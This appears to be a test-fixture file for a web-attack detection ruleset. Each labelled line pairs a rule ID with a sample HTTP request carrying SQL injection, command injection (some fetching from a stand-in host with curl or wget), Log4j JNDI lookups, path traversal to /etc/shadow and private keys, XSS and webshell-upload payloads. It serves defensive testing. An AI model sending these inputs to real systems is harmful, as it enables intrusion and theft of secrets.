+ssrf.scheme-file-body	POST /api/v1/import	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/xml	BODY <?xml version="1.0"?><!DOCTYPE d [<!ENTITY x SYSTEM  "file:///dev/null">]><d/>
+scanner.nikto-ua	GET /index.php	User-Agent: Mozilla/5.00 (NIKTO/2.5.0) (Evasions:None) (Test:Port Check)
+scanner.sqlmap-ua	GET /	User-Agent: SQLMap/1.8#stable
+nosql.key-ne-body	POST /api/v1/login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"user":"fixture","pin":{"$NE":null}}
+nosql.bracket-regex-query	GET /api/items?name[$Regex]=.	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ldap.close-objectclass-query	GET /directory/search?user=fixture)(OBJECTCLASS=*	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.quoted-equals-query	GET /catalog?name=x'+OR%09%09''='	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xpath.string-length-query	GET /catalog?id=1+and+String-Length(name)=4	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+rfi.include-http-query	GET /index.php?Include=HTTP://files.fixture.example/note.txt	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+deser.dotnet-objectdataprovider-body	POST /api/v1/orders	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODY {"$type":"system.windows.data.objectdataprovider, presentationframework"}
+deser.php-incomplete-class-query	GET /profile?data=__php_incomplete_class	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+webshell.upload-php-body	POST /media/upload	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: multipart/form-data; boundary=fixture-boundary-01	BODYESC --fixture-boundary-01\r\nContent-Disposition: form-data; name="file"; filename="fixture.PHP"\r\nContent-Type: application/octet-stream\r\n\r\nfixture\r\n--fixture-boundary-01--\r\n
+webshell.upload-aspx-body	POST /media/upload	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: multipart/form-data; boundary=fixture-boundary-01	BODYESC --fixture-boundary-01\r\nContent-Disposition: form-data; name="file"; filename="fixture.aspx"\r\nContent-Type: text/plain\r\n\r\nfixture\r\n--fixture-boundary-01--\r\n
+webshell.page-directive-body	POST /media/upload	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: multipart/form-data; boundary=fixture-boundary-01	BODYESC --fixture-boundary-01\r\nContent-Disposition: form-data; name="file"; filename="notes.txt"\r\nContent-Type: text/plain\r\n\r\n<%@  Page Language="C#" %>fixture\r\n--fixture-boundary-01--\r\n
+webshell.name-c99-path	GET /uploads/C99.PHP	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.quote-comment-body	POST /login	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY username=admin%27--&password=x
+sqli.quote-sp-comment-query	GET /item?id=1%27+%20--+	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.paren-comment-query	GET /item?id=1%27%29--	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.subst-open-query	GET /lookup?host=a%24%28echo+x%29	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.amp-echo-query	GET /lookup?host=a%26ECHO%20x	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.semi-id-semi-query	GET /lookup?host=a%3BID%3B	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.pipe-id-amp-query	GET /lookup?host=a|ID&x=1	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+ssti.jndi-lookup-header	GET /	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	X-Api-Version: ${JNDI:ldap://fixture.invalid/a}
+ssti.log4j-lower-header	GET /	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Referer: %24%7Blower:j%7Dndi
+ssti.log4j-default-header	GET /	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	X-Forwarded-For: %24%7B::-j%7D%24%7B::-n%7Ddi
+ssti.log4j-env-header	GET /	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Cookie: a=${ENV:HOME}
+traversal.etc-passwd-query	GET /view?file=/etc/./passwd	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.etc-passwd-query	GET /view?file=/ETC//passwd	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.proc-self-query	GET /view?file=/proc/.//self/status	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.etc-passwd-body	POST /api/v1/view	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/json	BODYESC {"file":"\\/etc\\/.\\/passwd"}
+traversal.value-etc-query	GET /view?file=//etc/./hostname	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+sqli.comma-sleep-body	POST /search	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY q=a,SLEEP(0)
+sqli.ascii-substr-query	GET /products?id=ASCII(SUBSTR(a,1,1))	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.meta-refresh-query	GET /login?msg=%3CMETA%20%20HTTP-EQUIV%3Drefresh%3E	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+xss.base-tag-body	POST /comments	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY text=<BASE  HREF=x>
+xss.form-tag-query	GET /login?msg=%3CForm%20action%3Dx%3E	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+secretfile.dot-pem-end	GET /view?file=/srv/tls/PrivKey.pem	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+secretfile.dot-key-end	GET /view?file=/etc/ssl//private/site.key	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+secretfile.ssh-dir-body	POST /view	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY file=/home/a/.SSH/authorized_keys
+cmdi.address-chain	GET /tools/lookup?host=example.org%26who%5Eami	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.address-chain	GET /tools/lookup?host=example.org%26who%22%22ami	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+cmdi.address-chain	POST /tools/lookup	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36	Content-Type: application/x-www-form-urlencoded	BODY host=example.org%26w%27h%27oami
+cmdi.address-chain	GET /tools/lookup?host=example.org%26s%5Ce%22t%22	User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+traversal.dotdot-segment-slash-query	GET /view?v=../../notes.txt
+traversal.dotdot-slash-twice-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=../../notes.txt
+traversal.dotdot-segment-slash-query	GET /view?v=../../../notes.txt
+traversal.dotdot-slash-twice-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=../../../notes.txt
+traversal.dotdot-segment-slash-query	GET /view?v=images/../../../notes.txt
+traversal.dotdot-slash-twice-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=images/../../../notes.txt
+traversal.dotdot-backslash-twice-query	GET /view?v=..%5C..%5Cnotes.txt
+traversal.dotdot-backslash-twice-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=..%5C..%5Cnotes.txt
+traversal.dotdot-backslash-slash-query	GET /view?v=..%5C../notes.txt
+traversal.dotdot-backslash-slash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=..%5C../notes.txt
+traversal.dotdot-segment-slash-backslash-query	GET /view?v=../..%5Cnotes.txt
+traversal.dotdot-slash-backslash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=../..%5Cnotes.txt
+traversal.dots-four-slash-query	GET /view?v=....//....//notes.txt
+traversal.dots-four-slash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=....//....//notes.txt
+traversal.dots-four-backslash-query	GET /view?v=....%5C%5C....%5C%5Cnotes.txt
+traversal.dots-four-backslash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=....%5C%5C....%5C%5Cnotes.txt
+traversal.dotdot-segment-slash-query	GET /view?v=/var/../notes.txt
+traversal.dotdot-segment-backslash-query	GET /view?v=data%5C..%5Cnotes.txt
+traversal.dotdot-space-segment-slash-query	GET /view?v=docs/..+/notes.txt
+traversal.dotdot-space-segment-slash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=docs/..+/notes.txt
+traversal.dotdot-segment-slash-query	GET /view?v=![a](../../notes.txt)
+traversal.dotdot-slash-twice-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=![a](../../notes.txt)
+traversal.dotdot-segment-slash-query	GET /view?v=see+[notes](../../../notes.txt)
+traversal.dotdot-slash-twice-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=see+[notes](../../../notes.txt)
+traversal.value-etc-query	GET /view?v=/etc/hosts
+traversal.value-etc-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/etc/hosts
+traversal.etc-passwd-query	GET /view?v=/etc/passwd
+traversal.etc-passwd-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/etc/passwd
+traversal.etc-passwd-query	GET /view?v=x/etc/passwd
+traversal.etc-passwd-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x/etc/passwd
+traversal.etc-shadow-query	GET /view?v=/etc/shadow
+traversal.etc-shadow-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/etc/shadow
+traversal.value-usr-query	GET /view?v=/usr/share/doc/readme.txt
+traversal.value-usr-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/usr/share/doc/readme.txt
+traversal.rooted-file	GET /view?v=/var/log/app.log
+traversal.rooted-file	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/var/log/app.log
+traversal.rooted-file	GET /view?v=/var/lib/app/data.db
+traversal.rooted-file	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/var/lib/app/data.db
+traversal.proc-self-query	GET /view?v=/proc/self/environ
+traversal.proc-self-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/proc/self/environ
+traversal.dev-fd-query	GET /view?v=/dev/fd/3
+traversal.dev-fd-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/dev/fd/3
+traversal.value-tmp-query	GET /view?v=/tmp/fixture
+traversal.value-tmp-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/tmp/fixture
+traversal.value-root-query	GET /view?v=/root/notes.txt
+traversal.value-root-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/root/notes.txt
+traversal.rooted-file	GET /view?v=/opt/app/config.yml
+traversal.rooted-file	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/opt/app/config.yml
+traversal.rooted-file	GET /view?v=/srv/app/settings.ini
+traversal.rooted-file	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/srv/app/settings.ini
+traversal.value-drive-c-backslash-query	GET /view?v=C:%5CUsers%5CPublic%5Cnotes.txt
+traversal.value-drive-c-backslash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=C:%5CUsers%5CPublic%5Cnotes.txt
+traversal.value-drive-c-slash-query	GET /view?v=c:/users/public/notes.txt
+traversal.value-drive-c-slash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=c:/users/public/notes.txt
+traversal.value-drive-e-backslash-query	GET /view?v=E:%5Cbackup%5Csite.zip
+traversal.value-drive-e-backslash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=E:%5Cbackup%5Csite.zip
+traversal.value-env-windir-query	GET /view?v=%25windir%25%5Cwin.ini
+traversal.value-env-windir-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%25windir%25%5Cwin.ini
+traversal.rooted-file	GET /view?v=%5Cwindows%5Cwin.ini
+traversal.rooted-file	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%5Cwindows%5Cwin.ini
+traversal.short-name	GET /view?v=REPORT~1.DOC
+traversal.short-name	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=REPORT~1.DOC
+traversal.lfi-php-wrapper-query	GET /view?v=php://filter/resource=notes
+traversal.lfi-php-wrapper-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=php://filter/resource=notes
+traversal.lfi-php-wrapper-query	GET /view?v=php://input
+traversal.lfi-php-wrapper-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=php://input
+ssrf.scheme-file-query	GET /view?v=file:///a/notes.txt
+ssrf.scheme-file-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=file:///a/notes.txt
+traversal.null-byte-query !twice	GET /view?v=notes.txt%2500.png
+rfi.value-unc-query	GET /view?v=%5C%5C127.0.0.1%5Cshare%5Cnotes.txt
+traversal.unc-local	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%5C%5C127.0.0.1%5Cshare%5Cnotes.txt
+rfi.value-unc-query	GET /view?v=%5C%5Clocalhost%5Cshare%5Cnotes.txt
+traversal.unc-local	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%5C%5Clocalhost%5Cshare%5Cnotes.txt
+rfi.value-unc-query	GET /view?v=%5C%5Cfiles.fixture.example%5Cc$%5Cnotes.txt
+traversal.unc-local	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%5C%5Cfiles.fixture.example%5Cc$%5Cnotes.txt
+rfi.value-unc-query	GET /view?v=%5C%5C%3F%5CC:%5Cnotes.txt
+traversal.unc-local	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%5C%5C%3F%5CC:%5Cnotes.txt
+cmdi.pipe-sp-type-arg-query	GET /view?v=example.org+%7C+type+notes.txt
+cmdi.pipe-sp-type-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7C+type+notes.txt
+cmdi.pipe-sp-type-arg-query	GET /view?v=example.org%7C+type+notes.txt
+cmdi.pipe-sp-type-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%7C+type+notes.txt
+cmdi.pipe-type-arg-query	GET /view?v=example.org+%7Ctype+notes.txt
+cmdi.pipe-type-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7Ctype+notes.txt
+cmdi.pipe-type-arg-query	GET /view?v=example.org%7Ctype+notes.txt
+cmdi.pipe-type-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%7Ctype+notes.txt
+cmdi.address-chain	GET /view?v=example.org+%26+type+notes.txt
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%26+type+notes.txt
+cmdi.address-chain	GET /view?v=example.org%26type+notes.txt
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%26type+notes.txt
+cmdi.pipe-sp-type-arg-query	GET /view?v=example.org+%7C+type+C:%5Cnotes.txt
+cmdi.pipe-sp-type-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7C+type+C:%5Cnotes.txt
+cmdi.pipe-sp-type-arg-query	GET /view?v=example.org+%7C+type+%22notes.txt%22
+cmdi.pipe-sp-type-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7C+type+%22notes.txt%22
+cmdi.pipe-sp-findstr-query	GET /view?v=example.org+%7C+type+notes.txt+%7C+findstr+a
+cmdi.pipe-sp-findstr-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7C+type+notes.txt+%7C+findstr+a
+cmdi.pipe-sp-type-arg-query	GET /view?v=%7C+type+notes.txt
+cmdi.pipe-sp-type-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%7C+type+notes.txt
+cmdi.pipe-sp-dir-arg-query	GET /view?v=example.org+%7C+dir+C:%5C
+cmdi.pipe-sp-dir-arg-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7C+dir+C:%5C
+cmdi.address-chain	GET /view?v=example.org+%26+dir
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%26+dir
+cmdi.pipe-sp-ping-query	GET /view?v=example.org+%7C+ping+-n+1+example.org
+cmdi.pipe-sp-ping-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7C+ping+-n+1+example.org
+cmdi.pipe-sp-curl-query	GET /view?v=example.org+%7C+curl+http://www.fixture.example/
+cmdi.pipe-sp-curl-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%7C+curl+http://www.fixture.example/
+cmdi.semi-id-end	GET /view?v=example.org%3Bid
+cmdi.semi-id-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%3Bid
+cmdi.pipe-id-end	GET /view?v=example.org%7Cid
+cmdi.pipe-id-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%7Cid
+cmdi.address-chain !twice	GET /view?v=example.org%26%26id
+cmdi.address-chain !twice	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%26%26id
+cmdi.semi-uname-query	GET /view?v=example.org%3Buname+-a
+cmdi.semi-uname-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%3Buname+-a
+cmdi.semi-sp-echo-query	GET /view?v=example.org%3B+echo+fixture
+cmdi.address-chain	GET /view?v=example.org+%26+echo+fixture
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org+%26+echo+fixture
+cmdi.backtick-id-query	GET /view?v=example.org%60id%60
+cmdi.backtick-id-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%60id%60
+cmdi.backtick-id-query	GET /view?v=%60id%60
+cmdi.backtick-id-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%60id%60
+cmdi.backtick-id-query	GET /view?v=x+%60id%60+y
+cmdi.backtick-id-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x+%60id%60+y
+cmdi.subst-id-query	GET /view?v=$(id)
+cmdi.subst-id-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=$(id)
+cmdi.subst-open-query	GET /view?v=$(whoami)
+cmdi.subst-whoami-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=$(whoami)
+cmdi.backtick-whoami-query	GET /view?v=%60whoami%60
+cmdi.backtick-whoami-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%60whoami%60
+cmdi.backtick-echo-query	GET /view?v=%60echo+fixture%60
+cmdi.backtick-echo-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=%60echo+fixture%60
+cmdi.subst-curl-query	GET /view?v=$(curl+http://www.fixture.example/)
+cmdi.subst-curl-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=$(curl+http://www.fixture.example/)
+cmdi.subst-open-query	GET /view?v=$(wget+http://www.fixture.example/)
+cmdi.subst-wget-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=$(wget+http://www.fixture.example/)
+cmdi.address-chain	GET /view?v=example.org%26whoami
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%26whoami
+cmdi.address-chain	GET /view?v=example.org%26who%22%22ami
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%26who%22%22ami
+cmdi.pipe-whoami-query	GET /view?v=example.org%7Cw'h'oami
+cmdi.pipe-whoami-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%7Cw'h'oami
+cmdi.address-chain	GET /view?v=example.org%26ipconfig
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%26ipconfig
+cmdi.pipe-systeminfo-query	GET /view?v=example.org%7Csysteminfo
+cmdi.pipe-systeminfo-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%7Csysteminfo
+cmdi.address-chain	GET /view?v=example.org%26+net+user
+cmdi.address-chain	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=example.org%26+net+user
+cmdi.cmd-exe-query	GET /view?v=cmd.exe+/c+dir
+cmdi.cmd-exe-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=cmd.exe+/c+dir
+cmdi.cmd-exe-query	GET /view?v=cmd.exe
+cmdi.cmd-exe-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=cmd.exe
+cmdi.cmd-exe-query	GET /view?v=c:%5Cwindows%5Csystem32%5Ccmd.exe
+cmdi.cmd-exe-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=c:%5Cwindows%5Csystem32%5Ccmd.exe
+cmdi.cmd-slash-c-query	GET /view?v=cmd+/c+dir
+cmdi.cmd-slash-c-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=cmd+/c+dir
+cmdi.bin-sh-query	GET /view?v=/bin/sh+-c+id
+cmdi.bin-sh-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/bin/sh+-c+id
+cmdi.bin-sh-query	GET /view?v=/bin/sh
+cmdi.bin-sh-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/bin/sh
+cmdi.bin-bash-query	GET /view?v=/bin/bash+-i
+cmdi.bin-bash-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=/bin/bash+-i
+cmdi.powershell-query	GET /view?v=powershell+-nop+-c+fixture
+cmdi.powershell-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=powershell+-nop+-c+fixture
+cmdi.address-chain !twice	GET /view?v=192.0.2.1%26name
+cmdi.address-chain !twice	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=192.0.2.1%26name
+cmdi.address-chain !twice	GET /view?v=192.0.2.1%3Bname
+cmdi.address-chain !twice	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=192.0.2.1%3Bname
+cmdi.address-chain !twice	GET /view?v=localhost%7Cname
+cmdi.address-chain !twice	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=localhost%7Cname
+sqli.quote-comment-query	GET /view?v=x'--
+sqli.quote-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'--
+sqli.quote-comment-query	GET /view?v=x'--+
+sqli.quote-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'--+
+sqli.quote-sp-comment-query	GET /view?v=x'+--
+sqli.quote-sp-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+--
+sqli.quote-comment-query	GET /view?v=x'--y
+sqli.quote-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'--y
+sqli.quote-comment-query	GET /view?v=x'--y'
+sqli.quote-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'--y'
+sqli.quote-comment-query	GET /view?v='--
+sqli.quote-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v='--
+sqli.quote-semi-comment-query	GET /view?v=x'%3B--
+sqli.quote-semi-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'%3B--
+sqli.paren-comment-query	GET /view?v=x')--
+sqli.paren-comment-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x')--
+sqli.quote-hash-end	GET /view?v=x'%23
+sqli.quote-hash-end	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'%23
+sqli.quote-open-comment-query	GET /view?v=x'/*
+sqli.quoted-equals-query	GET /view?v=x'+or+'1'='1
+sqli.tautology-quoted-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+or+'1'='1
+sqli.tautology-number-query	GET /view?v=x'+or+1=1
+sqli.tautology-number-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+or+1=1
+sqli.tautology-dquote-query	GET /view?v=x%22+or+1=1
+sqli.tautology-dquote-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x%22+or+1=1
+sqli.quote-or-true-query	GET /view?v=x'+or+true
+sqli.quote-or-true-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+or+true
+sqli.dquote-and-false-query	GET /view?v=x%22+and+false
+sqli.dquote-and-false-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x%22+and+false
+sqli.tautology-and-query	GET /view?v=x'+and+1=1
+sqli.tautology-and-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+and+1=1
+sqli.quote-and-subselect-query	GET /view?v=x'+and+(select+1)=1
+sqli.quote-and-subselect-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+and+(select+1)=1
+sqli.quote-concat-quote-query	GET /view?v=x'%7C%7C'y
+sqli.quote-concat-quote-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'%7C%7C'y
+sqli.quote-concat-paren-query	GET /view?v=x'%7C%7C(select+1)
+sqli.quote-concat-paren-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'%7C%7C(select+1)
+sqli.quote-operator !twice	GET /view?v=x'+%7C%7C+1
+sqli.quote-operator !twice	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+%7C%7C+1
+sqli.quote-operator !twice	GET /view?v=x'+%26%26+1
+sqli.quote-operator !twice	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=x'+%26%26+1
+sqli.union-select-query	GET /view?v=1+union+select+null,null
+sqli.union-select-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=1+union+select+null,null
+sqli.union-all-select-query	GET /view?v=1+union+all+select+null
+sqli.union-all-select-body	POST /view	Content-Type: application/x-www-form-urlencoded	BODY v=1+union+all+select+null
